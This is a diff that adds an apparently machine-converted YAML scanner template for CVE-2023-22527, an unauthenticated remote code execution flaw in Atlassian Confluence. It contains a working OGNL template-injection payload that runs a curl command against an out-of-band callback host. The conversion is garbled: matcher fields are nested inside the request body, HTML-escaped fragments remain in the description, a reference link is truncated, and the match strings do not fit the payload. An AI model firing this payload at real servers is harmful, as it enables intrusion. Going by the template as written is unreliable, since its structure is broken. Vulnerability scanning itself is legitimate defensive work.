@@ -1,0 +1,111 @@
+Id:
+VulnIde: 'vuln-Tss-4996'
+Name: 'CVE-2023-22527'
+CVEId: 'CVE-2023-22527'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/template/aui/text-inline.vm'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      label=\u0027%2b#request\u005b\u0027.KEY_velocity.struts2.context\u0027\u005d.internalGet(\u0027ognl\u0027).findValue(#parameters.x,{})%2b\u0027&x=(new freemarker.template.utility.Execute()).exec({"curl {{interactsh-url}}"})
+      matchers-condition: and
+      matchers:
+      - type: word
+      words:
+      - 'Empty{name='
+      - type: word
+      part: interactsh_protocol
+      words:
+      - dns%3C/pre%3E
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2023-22527
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E %3Cpre class="brush:bash;toolbar:false"%3Eid: CVE-2023-22527
+  info:
+   name: Atlassian Confluence - Remote Code Execution
+   author: iamnooob,rootxharsh,pdresearch
+   severity: critical
+   description: |
+   A template injection vulnerability on older versions of Confluence Data Center and Server allows an unauthenticated attacker to achieve RCE on an affected instance. Customers using an affected version must take immediate action.
+   Most recent supported versions of Confluence Data Center and Server are not affected by this vulnerability as it was ultimately mitigated during regular version updates. However, Atlassian recommends that customers take care to install the latest version to protect their instances from non-critical vulnerabilities outlined in Atlassian’s January Security Bulletin.
+   reference:
+   - https://confluence.atlassian.com/pages/viewpage.action?pageId=1333335615
+   - https://jira.atlassian.com/browse/CONFSERVER-93833
+   - https://blog.projectdiscovery.io/atlassian-confluence-s
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-6475）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=106475
+  https://confluence.atlassian.com/pages/viewpage.action?pageId=1333335615
+  https://jira.atlassian.com/browse/CONFSERVER-93833
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2023-22527
+    Description: |
+      【语料描述】CVE-2023-22527
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E %3Cpre class="brush:bash;toolbar:false"%3Eid: CVE-2023-22527
+      info:
+       name: Atlassian Confluence - Remote Code Execution
+       author: iamnooob,rootxharsh,pdresearch
+       severity: critical
+       description: |
+       A template injection vulnerability on older versions of Confluence Data Center and Server allows an unauthenticated attacker to achieve RCE on an affected instance. Customers using an affected version must take immediate action.
+       Most recent supported versions of Confluence Data Center and Server are not affected by this vulnerability as it was ultimately mitigated during regular version updates. However, Atlassian recommends that customers take care to install the latest version to protect their instances from non-critical vulnerabilities outlined in Atlassian’s January Security Bulletin.
+       reference:
+       - https://confluence.atlassian.com/pages/viewpage.action?pageId=1333335615
+       - https://jira.atlassian.com/browse/CONFSERVER-93833
+       - https://blog.projectdiscovery.io/atlassian-confluence-s
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-6475）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-6475)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-6475). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
